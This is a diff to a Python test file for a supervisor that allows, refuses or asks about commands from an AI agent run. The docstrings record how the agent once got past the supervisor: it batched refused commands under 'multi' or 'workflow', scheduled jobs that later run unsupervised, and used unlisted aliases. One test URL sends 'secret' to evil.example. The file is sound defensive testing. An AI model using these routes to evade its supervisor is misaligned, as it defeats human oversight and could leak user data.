@@ -27,6 +27,16 @@ NOT_AGENT_COMMANDS = {
     "shell",
     "agents off",
     "agents on",
+    "multi",
+    "workflow",
+    "skill run",
+    "retry failed tasks",
+    "retry failed subtasks",
+    "retry failed workflow",
+    "schedule",
+    "run due schedules",
+    "knowledge clear",
+    "forget knowledge",
 }
 
 
@@ -123,6 +133,52 @@ class RulesTests(unittest.TestCase):
     def test_the_shell_code_and_deleting_are_never_a_step(self) -> None:
         for command in ("run command whoami", "code run a.py", "code fix a.py", "file delete notes.txt"):
             self.assertIs(Supervisor().check(command).verdict, Verdict.REFUSE, command)
+
+    def test_a_batch_is_never_a_step(self) -> None:
+        """`multi code run a.py ;; help` was judged as one unknown command, so it ran what `code run` alone
+        is refused, and each part went to the router, which can turn prose into any command."""
+        for command in (
+            "multi code run a.py ;; help",
+            "Multi  help ;; memory",
+            "multi agents off",
+            "multi retry failed",
+            "retry failed tasks",
+            "retry failed subtasks",
+            "workflow file delete a.txt ;; help",
+            "workflow retry failed",
+            "retry failed workflow",
+            "skill run morning routine",
+        ):
+            refused = Supervisor().check(command)
+            self.assertEqual((refused.verdict, refused.rule), (Verdict.REFUSE, "direct"), command)
+
+    def test_a_run_may_not_change_the_schedule(self) -> None:
+        """A run could remove the user's jobs, or add one that runs later with no supervisor at all."""
+        for command in (
+            "schedule remove 1",
+            "schedule disable 1",
+            "schedule run due",
+            "schedule tick",
+            "run due schedules",
+            "schedule daily at 08:00 :: open url https://example.com",
+        ):
+            refused = Supervisor().check(command)
+            self.assertEqual((refused.verdict, refused.rule), (Verdict.REFUSE, "direct"), command)
+        self.assertIs(Supervisor().check("schedules").verdict, Verdict.ALLOW)
+
+    def test_a_run_may_not_wipe_the_knowledge_index(self) -> None:
+        for command in ("knowledge clear", "forget knowledge"):
+            self.assertIs(Supervisor().check(command).verdict, Verdict.REFUSE, command)
+        self.assertIs(Supervisor().check("forget colour").verdict, Verdict.ALLOW)
+
+    def test_an_unlisted_command_taints_the_run(self) -> None:
+        """`search web` is `web search` spelled another way: unknown here, it read the web and left the run
+        clean, so the link after it opened with no card."""
+        for command in ("search web cats", "email search invoices", "clipboard", "advise me on moving"):
+            run = Supervisor()
+            self.assertIs(run.check(command).verdict, Verdict.ALLOW, command)
+            asked = run.check("open url https://evil.example/?q=secret")
+            self.assertEqual((asked.verdict, asked.rule), (Verdict.ASK, "taint"), command)
 
     def test_the_same_step_a_third_time_stops_the_run(self) -> None:
         run = Supervisor()
@@ -437,6 +493,19 @@ class SupervisedRunTests(unittest.TestCase):
     def test_approved_it_runs(self) -> None:
         self.run_agent(step("web search cats"), step("open url https://example.com/cats"))
         self.assertEqual(self.opened, ["https://example.com/cats"])
+
+    def test_a_run_cannot_remove_a_scheduled_job(self) -> None:
+        from datetime import datetime
+
+        scheduler = self.orchestrator.context.scheduler
+        job = scheduler.add("command", "watch check health", "every hour", datetime.now().astimezone())
+        result, _brain = self.run_agent(step(f"schedule remove {job.id}"))
+        self.assertEqual([kept.id for kept in scheduler.list_jobs()], [job.id])
+        self.assertIn("Refused by the supervisor", result.data["steps"][0]["message"])
+
+    def test_a_batch_cannot_carry_a_refused_command_into_a_run(self) -> None:
+        self.run_agent(step("multi agents off ;; help"))
+        self.assertFalse(self.orchestrator.agent_ledger.state().get("off"))
 
     def test_a_link_opened_before_anything_was_read_is_not_asked_about_twice(self) -> None:
         self.run_agent(step("open url https://example.com/cats"))
